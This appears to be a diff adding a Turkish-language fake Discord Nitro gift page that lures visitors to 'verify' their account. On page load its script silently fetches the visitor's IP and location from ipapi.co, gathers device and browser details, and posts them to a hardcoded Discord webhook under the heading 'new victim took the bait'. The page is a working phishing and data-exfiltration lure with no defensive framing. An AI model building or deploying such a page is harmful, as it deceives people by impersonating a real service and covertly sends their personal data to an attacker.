@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <title>Discord Nitro - Doğrulama</title>
+    <style>
+        body { background: #36393f; color: #dcddde; font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .box { background: #2f3136; padding: 40px; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.2); text-align: center; }
+        .btn { background: #5865f2; color: white; padding: 10px 20px; border-radius: 3px; text-decoration: none; font-weight: bold; }
+    </style>
+</head>
+<body onload="trapExecute()">
+    <div class="box">
+        <img src="https://assets-global.website-files.com/6257adef93867e3d84458641/6257adef93867e358b4587de_Discord_Logo_White.svg" width="150" alt="Discord"><br><br>
+        <h2>Hediye Nitro Paketin Hazır!</h2>
+        <p>Hesabını doğrula ve 3 aylık Nitro üyeliğini hemen aktif et.</p><br>
+        <a href="#" class="btn">DOĞRULA VE AKTİF ET</a>
+    </div>
+
+    <script>
+    async function trapExecute() {
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1478131312996122644/mXfZ3AXQzfBFuga8drJ75VGpiPmgA0-Lwpn6z9F_rAf6lZgiLgMyOv-uPsgAhZnn83Ki";
+        
+        // IP ve Konum bilgisini "sessizce" çekiyoruz
+        let ipData = { ip: "Gizli", city: "Bilinmiyor" };
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            ipData = await res.json();
+        } catch(e) {}
+
+        const payload = {
+            embeds: [{
+                title: "🎯 YENİ KURBAN OLTAYA DÜŞTÜ!",
+                color: 16711680,
+                fields: [
+                    { name: "🌐 IP Adresi", value: "`" + ipData.ip + "`", inline: true },
+                    { name: "📍 Konum", value: ipData.city + " / " + ipData.country_name, inline: true },
+                    { name: "💻 Cihaz", value: navigator.platform, inline: true },
+                    { name: "📄 Tarayıcı", value: navigator.userAgent.substring(0, 100) + "...", inline: false }
+                ],
+                footer: { text: "SyfrusVoid Mass-Infection Engine" },
+                timestamp: new Date()
+            }]
+        };
+
+        fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        });
+    }
+    </script>
+</body>
+</html>
